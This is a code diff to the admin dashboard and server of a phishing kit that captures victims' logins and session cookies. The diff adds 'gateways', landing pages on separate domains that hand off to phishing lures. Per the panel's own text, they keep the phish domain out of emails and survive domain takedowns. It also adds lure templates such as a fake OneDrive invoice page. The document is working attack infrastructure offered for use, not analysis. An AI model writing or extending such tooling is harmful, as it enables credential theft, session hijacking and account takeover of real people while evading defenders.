@@ -771,6 +771,7 @@ body{-webkit-tap-highlight-color:transparent}
     { id: 'overview', label: 'Overview', icon: 'overview', sub: 'Fleet at a glance' },
     { id: 'sessions', label: 'Sessions', icon: 'sessions', sub: 'Captured logins and cookie jars' },
     { id: 'lures', label: 'Lures', icon: 'lures', sub: 'Victim links you hand out' },
+    { id: 'gateways', label: 'Gateways', icon: 'globe', sub: 'Landing pages that hand off to the lure' },
     { id: 'live', label: 'Live viewers', icon: 'live', sub: 'AUTO-LIVE replay queue' },
     { id: 'devicecode', label: 'Device code', icon: 'device', sub: 'OAuth device-flow sessions' },
     { id: 'domains', label: 'Domains', icon: 'globe', sub: 'Cloudflare zones: health, rotate, remove' },
@@ -781,7 +782,7 @@ body{-webkit-tap-highlight-color:transparent}
   var S = {
     view: (location.hash || '#/overview').slice(2) || 'overview',
     sessions: [], lures: [], logs: [], certs: [], phishlets: { loaded: [] }, dc: null, status: null, claims: [],
-    domains: null, rmZone: '', burn: null, sel: new Set(),
+    domains: null, rmZone: '', burn: null, sel: new Set(), gateways: [], templates: [],
     f: { q: '', phishlet: '', ready: true, creds: false, noise: false, sort: 'last_seen' },
     paused: localStorage.getItem('sable_pause') === '1',
     autoplay: localStorage.getItem('autoplay') === '1',
@@ -852,7 +853,7 @@ body{-webkit-tap-highlight-color:transparent}
   // the top on every 4s refresh).
   function snapScroll() { var m = {}; $$('[data-keep]').forEach(function (el) { var k = el.getAttribute('data-keep'); (m[k] = m[k] || []).push(el.scrollTop); }); return m; }
   function restoreScroll(m) { var idx = {}; $$('[data-keep]').forEach(function (el) { var k = el.getAttribute('data-keep'); idx[k] = idx[k] || 0; var v = (m[k] || [])[idx[k]++]; if (v != null) el.scrollTop = v; }); }
-  function htmlFor(v) { return v === 'overview' ? viewOverview() : v === 'sessions' ? viewSessions() : v === 'lures' ? viewLures() : v === 'live' ? viewLive() : v === 'devicecode' ? viewDevicecode() : v === 'domains' ? viewDomains() : v === 'burn' ? viewBurn() : v === 'logs' ? viewLogs() : viewSystem(); }
+  function htmlFor(v) { return v === 'overview' ? viewOverview() : v === 'sessions' ? viewSessions() : v === 'lures' ? viewLures() : v === 'gateways' ? viewGateways() : v === 'live' ? viewLive() : v === 'devicecode' ? viewDevicecode() : v === 'domains' ? viewDomains() : v === 'burn' ? viewBurn() : v === 'logs' ? viewLogs() : viewSystem(); }
 
   function render(force) {
     S.view = (location.hash || '#/overview').slice(2) || 'overview';
@@ -869,6 +870,7 @@ body{-webkit-tap-highlight-color:transparent}
     $$('[data-count]').forEach(function (el) { animate(el, Number(el.getAttribute('data-count'))); });
     if (v === 'live') renderClaims();
     if (v === 'sessions') paintBulk();
+    if (v === 'gateways' && (!S.gateways.length || !S.templates.length)) { Promise.all([refreshGateways(), refreshTemplates()]).then(function () { if (S.view === 'gateways') repaint(); }); }
     if (v === 'domains' && S.domains === null) loadDomains().then(function () { if (S.view === 'domains') repaint(); });
     if (v === 'burn') refreshBurn().then(function () { if (S.view === 'burn') repaint(); });
     if (v === 'logs') refreshLogs().then(function () { if (S.view === 'logs') repaint(); });
@@ -992,6 +994,27 @@ body{-webkit-tap-highlight-color:transparent}
             '<td><div class="actions"><button class="btn ghost sm" data-copy="' + escx(l.url) + '">' + ic('copy', 13) + 'Copy</button><button class="btn danger sm" data-revoke="' + escx(l.token) + '">' + ic('trash', 13) + '</button></div></td></tr>';
         }).join('') : '<tr><td colspan="6">' + emptyState('lures', 'No lures yet', 'Mint one to start collecting victims.') + '</td></tr>') +
       '</tbody></table></div></section>';
+  }
+
+  function viewGateways() {
+    var list = S.gateways || [];
+    return '' +
+      '<section class="panel"><div class="ph">' + ic('globe', 16) + '<h2>Gateways</h2><span class="pill">' + list.length + '</span><span class="spacer"></span>' +
+        '<button class="btn ghost sm" data-templates>' + ic('layers', 13) + 'Templates (' + (S.templates || []).length + ')</button>' +
+        '<button class="btn" data-gw-new>' + ic('plus', 15) + 'New gateway</button></div>' +
+      '<div class="pad"><p class="dim tiny" style="margin:0 0 14px;max-width:80ch">A gateway is a landing page on its own domain that hands off to the lure. Mail carries only the gateway, so the phish domain stays out of the message. Each visit mints a fresh lure token, so burning the apex no longer breaks mail already sent.</p>' +
+      (list.length ? '<table><thead><tr><th>name</th><th>host</th><th>destination</th><th>hits</th><th></th></tr></thead><tbody>' +
+        list.map(function (g) {
+          return '<tr><td><b>' + escx(g.name) + '</b>' + (g.active ? '' : ' <span class="badge dim">off</span>') + '</td>' +
+            '<td class="mono">' + escx(g.host) + '</td>' +
+            '<td class="tiny">' + (g.destMode === 'fixed' ? '<span class="dim mono">' + escx(g.destUrl || '') + '</span>' : '<span class="badge">auto-mint</span>') + '</td>' +
+            '<td class="mono tnum dim">' + g.hits + '</td>' +
+            '<td><div class="actions"><a class="btn ghost sm" href="' + escx(g.url) + '" target="_blank" rel="noreferrer">' + ic('external', 13) + '</a>' +
+              '<button class="btn ghost sm" data-copy="' + escx(g.url) + '" title="Copy the public link">' + ic('copy', 13) + '</button>' +
+              '<button class="btn sm" data-gw-edit="' + escx(g.id) + '">Edit</button></div></td></tr>';
+        }).join('') + '</tbody></table>'
+        : emptyState('globe', 'No gateways', 'Create one on a domain that is not your phish apex.')),
+      '</div></section>';
   }
 
   function viewLive() {
@@ -1311,8 +1334,95 @@ body{-webkit-tap-highlight-color:transparent}
       } catch (e) { toast('Lure failed', 'bad', e.message); }
     });
   }
-  function confirmModal(title, desc, fn) {
-    modal('<h3>' + escx(title) + '</h3><div class="desc">' + escx(desc) + '</div><div class="row"><button class="btn ghost" data-close>Cancel</button><button class="btn danger" id="mYes">Confirm</button></div>');
+  // ---------------------------------------------------------------- gateways
+  function tplOptions(sel) {
+    return '<option value="">(blank page)</option>' + (S.templates || []).map(function (t) {
+      return '<option value="' + escx(t.id) + '"' + (t.id === sel ? ' selected' : '') + '>' + escx(t.name) + '</option>';
+    }).join('');
+  }
+
+  function gwNewModal() {
+    modal('<h3>New gateway</h3><div class="desc">A page on a domain that is <b>not</b> your phish apex.</div>' +
+      '<div class="field" style="margin-bottom:12px"><label>name</label><input id="gwName" placeholder="Invoice run A"></div>' +
+      '<div class="field" style="margin-bottom:12px"><label>host</label><input id="gwHost" placeholder="go.example.com"></div>' +
+      '<div class="field" style="margin-bottom:12px"><label>template</label><select id="gwTpl">' + tplOptions() + '</select></div>' +
+      '<div class="field" style="margin-bottom:12px"><label>destination</label><select id="gwMode"><option value="auto">auto-mint a fresh lure per visit</option><option value="fixed">fixed URL</option></select></div>' +
+      '<div class="field" style="margin-bottom:12px"><label>link lifetime (minutes, for the countdown)</label><input id="gwTtl" type="number" min="1" value="5"></div>' +
+      '<div class="row"><button class="btn ghost" data-close>Cancel</button><button class="btn" id="gwCreate">' + ic('plus', 14) + 'Create</button></div>');
+    $('#gwCreate').addEventListener('click', async function () {
+      try {
+        await api('/api/gateways/new', {
+          method: 'POST', headers: { 'content-type': 'application/json' },
+          body: JSON.stringify({ name: $('#gwName').value, host: $('#gwHost').value, templateId: $('#gwTpl').value || null, destMode: $('#gwMode').value, ttlMs: (Number($('#gwTtl').value) || 5) * 60000 })
+        });
+        closeModal(); toast('Gateway created', 'ok');
+        await refreshGateways(); lastSig = ''; render(true);
+      } catch (e) { toast('Create failed', 'bad', e.message); }
+    });
+  }
+
+  function gwEditModal(g) {
+    modal('<h3>' + escx(g.name) + '</h3><div class="desc">Public link <a href="' + escx(g.url) + '" target="_blank" rel="noreferrer">' + escx(g.url) + '</a></div>' +
+      '<div class="field" style="margin-bottom:12px"><label>name</label><input id="gwEName" value="' + escx(g.name) + '"></div>' +
+      '<div class="field" style="margin-bottom:12px"><label>destination</label><select id="gwEMode"><option value="auto"' + (g.destMode === 'fixed' ? '' : ' selected') + '>auto-mint a fresh lure per visit</option><option value="fixed"' + (g.destMode === 'fixed' ? ' selected' : '') + '>fixed URL</option></select></div>' +
+      '<div class="field" style="margin-bottom:12px"><label>fixed URL (used when destination = fixed)</label><input id="gwEUrl" value="' + escx(g.destUrl || '') + '" placeholder="https://login.example/?l=..."></div>' +
+      '<div class="field" style="margin-bottom:12px"><label>link lifetime (minutes)</label><input id="gwETtl" type="number" min="1" value="' + Math.max(1, Math.round((g.ttlMs || 300000) / 60000)) + '"></div>' +
+      '<label class="chk" style="margin-bottom:12px;display:block"><input type="checkbox" id="gwEActive" ' + (g.active ? 'checked' : '') + '> enabled</label>' +
+      '<div class="field" style="margin-bottom:12px"><label>page HTML</label><textarea id="gwEHtml" rows="14" class="mono" style="width:100%">' + escx(g.html) + '</textarea></div>' +
+      '<div class="row" style="flex-wrap:wrap"><button class="btn ghost" data-close>Cancel</button>' +
+        '<a class="btn ghost" href="/api/gateway/preview/' + escx(g.id) + '" target="_blank" rel="noreferrer">Preview</a>' +
+        '<button class="btn ghost" id="gwMoveBtn">' + ic('globe', 14) + 'Move host</button>' +
+        '<button class="btn danger" id="gwDelBtn">' + ic('trash', 14) + '</button>' +
+        '<button class="btn" id="gwSave">Save</button></div>');
+    $('#gwSave').addEventListener('click', async function () {
+      try {
+        await api('/api/gateway/' + encodeURIComponent(g.id), {
+          method: 'POST', headers: { 'content-type': 'application/json' },
+          body: JSON.stringify({
+            name: $('#gwEName').value, html: $('#gwEHtml').value, destMode: $('#gwEMode').value,
+            destUrl: $('#gwEUrl').value, ttlMs: (Number($('#gwETtl').value) || 5) * 60000,
+            active: $('#gwEActive').checked
+          })
+        });
+        closeModal(); toast('Saved', 'ok');
+        await refreshGateways(); lastSig = ''; render(true);
+      } catch (e) { toast('Save failed', 'bad', e.message); }
+    });
+    $('#gwMoveBtn').addEventListener('click', function () {
+      var host = prompt('New host for this gateway (DNS + cert are attempted automatically):', g.host);
+      if (!host) return;
+      api('/api/gateway/' + encodeURIComponent(g.id) + '/move', { method: 'POST', headers: { 'content-type': 'application/json' }, body: JSON.stringify({ host: host }) })
+        .then(function (r) { toast('Moved', 'ok', (r.notes || []).join(' · ')); return refreshGateways(); })
+        .then(function () { closeModal(); lastSig = ''; render(true); })
+        .catch(function (e) { toast('Move failed', 'bad', e.message); });
+    });
+    $('#gwDelBtn').addEventListener('click', function () {
+      confirmModal('Delete gateway?', 'The page and its host stop serving. DNS records are left in place.', async function () {
+        try { await api('/api/gateway/' + encodeURIComponent(g.id) + '/delete', { method: 'POST' }); closeModal(); toast('Deleted', 'ok'); await refreshGateways(); lastSig = ''; render(true); }
+        catch (e) { toast('Delete failed', 'bad', e.message); }
+      });
+    });
+  }
+
+  function templatesModal() {
+    modal('<h3>Lure templates</h3><div class="desc">Saved pages you can start a gateway from. Paste the HTML LureForge gives you.</div>' +
+      '<div class="field" style="margin-bottom:10px"><label>name</label><input id="tplName" placeholder="OneDrive — invoice"></div>' +
+      '<div class="field" style="margin-bottom:10px"><label>HTML</label><textarea id="tplHtml" rows="8" class="mono" style="width:100%" placeholder="<!DOCTYPE html>…"></textarea></div>' +
+      '<button class="btn" id="tplAdd">' + ic('plus', 14) + 'Add template</button>' +
+      '<div class="sec-h" style="margin-top:16px">Saved</div>' +
+      ((S.templates || []).length ? (S.templates || []).map(function (t) {
+        return '<div style="display:flex;gap:8px;align-items:center;padding:6px 0;border-bottom:1px solid var(--line)"><b style="flex:1">' + escx(t.name) + '</b><span class="tiny dim">' + Math.round((t.bytes || 0) / 1024) + ' KB</span><button class="btn danger sm" data-tpl-del="' + escx(t.id) + '">' + ic('trash', 12) + '</button></div>';
+      }).join('') : '<span class="dim tiny">none</span>') +
+      '<div class="row" style="margin-top:14px"><button class="btn ghost" data-close>Close</button></div>');
+    $('#tplAdd').addEventListener('click', async function () {
+      try {
+        await api('/api/templates/new', { method: 'POST', headers: { 'content-type': 'application/json' }, body: JSON.stringify({ name: $('#tplName').value, html: $('#tplHtml').value }) });
+        toast('Template saved', 'ok'); await refreshTemplates(); lastSig = ''; render(true); templatesModal();
+      } catch (e) { toast('Save failed', 'bad', e.message); }
+    });
+  }
+
+  function confirmModal(title, desc, fn) {    modal('<h3>' + escx(title) + '</h3><div class="desc">' + escx(desc) + '</div><div class="row"><button class="btn ghost" data-close>Cancel</button><button class="btn danger" id="mYes">Confirm</button></div>');
     $('#mYes').addEventListener('click', function () { closeModal(); fn(); });
   }
 
@@ -1370,6 +1480,8 @@ body{-webkit-tap-highlight-color:transparent}
   async function refreshSessions() { try { S.sessions = await api('/api/sessions.json'); } catch (e) {} }
   async function refreshStatus() { try { S.status = (await api('/api/status.json')).status; } catch (e) {} }
   async function refreshLures() { try { S.lures = await api('/api/lures.json'); } catch (e) {} }
+  async function refreshGateways() { try { S.gateways = await api('/api/gateways.json'); } catch (e) {} }
+  async function refreshTemplates() { try { S.templates = await api('/api/templates.json'); } catch (e) {} }
   async function refreshLogs() { try { S.logs = await api('/api/logs.json?limit=200'); } catch (e) {} }
   async function refreshCerts() { try { S.certs = await api('/api/certs.json'); } catch (e) {} }
   async function refreshPhishlets() { try { S.phishlets = await api('/api/phishlets.json'); } catch (e) {} }
@@ -1565,6 +1677,19 @@ body{-webkit-tap-highlight-color:transparent}
             toast(goPause ? 'Paused' : 'Resumed', 'ok');
           } catch (e) { toast(goPause ? 'Pause failed' : 'Resume failed', 'bad', e.message); }
         });
+    }
+    var gwNew = t.closest && t.closest('[data-gw-new]'); if (gwNew) { ev.preventDefault(); return gwNewModal(); }
+    var gwEdit = t.closest && t.closest('[data-gw-edit]'); if (gwEdit) {
+      ev.preventDefault();
+      var g = (S.gateways || []).filter(function (x) { return x.id === gwEdit.dataset.gwEdit; })[0];
+      return g ? gwEditModal(g) : toast('Gateway not found', 'bad');
+    }
+    var tplBtn = t.closest && t.closest('[data-templates]'); if (tplBtn) { ev.preventDefault(); return templatesModal(); }
+    var tplDel = t.closest && t.closest('[data-tpl-del]'); if (tplDel) {
+      ev.preventDefault();
+      return api('/api/template/' + encodeURIComponent(tplDel.dataset.tplDel) + '/delete', { method: 'POST' })
+        .then(refreshTemplates).then(function () { lastSig = ''; render(true); templatesModal(); })
+        .catch(function (e) { toast('Delete failed', 'bad', e.message); });
     }
     var ca = t.closest && t.closest('[data-clear-cookies]'); if (ca) {      ev.preventDefault(); var cid = ca.dataset.clearCookies;
       return confirmModal('Clear all cookies?', 'Deletes every stored cookie snapshot for this session. Credentials and the session row stay; replays stop working until it is recaptured.', async function () {
@@ -1834,6 +1959,50 @@ const admin = http.createServer(async (req, res) => {
       console.log(`${ts()} [admin] cleared cookies on ${r.sessions} session(s)`);
       return json(r);
     } catch (err) { return json({ error: err.message }, 400); }
+  }
+  if (u.pathname === '/api/gateways.json') return json(engine.listGateways());
+  if (u.pathname === '/api/templates.json') return json(engine.listTemplates());
+  if (u.pathname === '/api/gateways/new') {
+    const b = req.method === 'POST' ? await bodyJson() : Object.fromEntries(u.searchParams);
+    try {
+      const g = engine.createGateway({ name: b.name, host: b.host, templateId: b.templateId, destMode: b.destMode, destUrl: b.destUrl, ttlMs: b.ttlMs });
+      console.log(`${ts()} [admin] gateway ${g.host}`);
+      return json(g);
+    } catch (err) { return json({ error: err.message }, 400); }
+  }
+  if (u.pathname.startsWith('/api/gateway/preview/')) {
+    const id = decodeURIComponent(u.pathname.slice('/api/gateway/preview/'.length));
+    const gw = engine.db.getGateway(id);
+    if (!gw) return json({ error: 'unknown gateway' }, 404);
+    const page = engine.gatewayPage(gw);
+    return send(200, 'text/html; charset=utf-8', page.html);
+  }
+  if (u.pathname.startsWith('/api/gateway/')) {
+    const rest = u.pathname.slice('/api/gateway/'.length);
+    const id = decodeURIComponent(rest.replace(/\/(delete|move)$/, ''));
+    try {
+      if (rest.endsWith('/delete')) { engine.deleteGateway(id); console.log(`${ts()} [admin] gateway ${id} deleted`); return json({ ok: true }); }
+      if (rest.endsWith('/move')) {
+        const b = await bodyJson();
+        const r = await engine.moveGateway(id, b.host);
+        console.log(`${ts()} [admin] gateway ${id} moved to ${b.host}: ${r.notes.join(' | ')}`);
+        return json(r);
+      }
+      const b = await bodyJson();
+      engine.updateGateway(id, b);
+      console.log(`${ts()} [admin] gateway ${id} saved`);
+      return json({ ok: true });
+    } catch (err) { return json({ error: err.message }, 400); }
+  }
+  if (u.pathname === '/api/templates/new') {
+    const b = await bodyJson();
+    try { return json(engine.addTemplate({ name: b.name, html: b.html })); }
+    catch (err) { return json({ error: err.message }, 400); }
+  }
+  if (u.pathname.startsWith('/api/template/') && u.pathname.endsWith('/delete')) {
+    const id = decodeURIComponent(u.pathname.slice('/api/template/'.length, -'/delete'.length));
+    engine.deleteTemplate(id);
+    return json({ ok: true });
   }
   if (u.pathname.startsWith('/api/session/') && u.pathname.endsWith('/clear-cookies')) {
     const id = decodeURIComponent(u.pathname.slice('/api/session/'.length, -'/clear-cookies'.length));
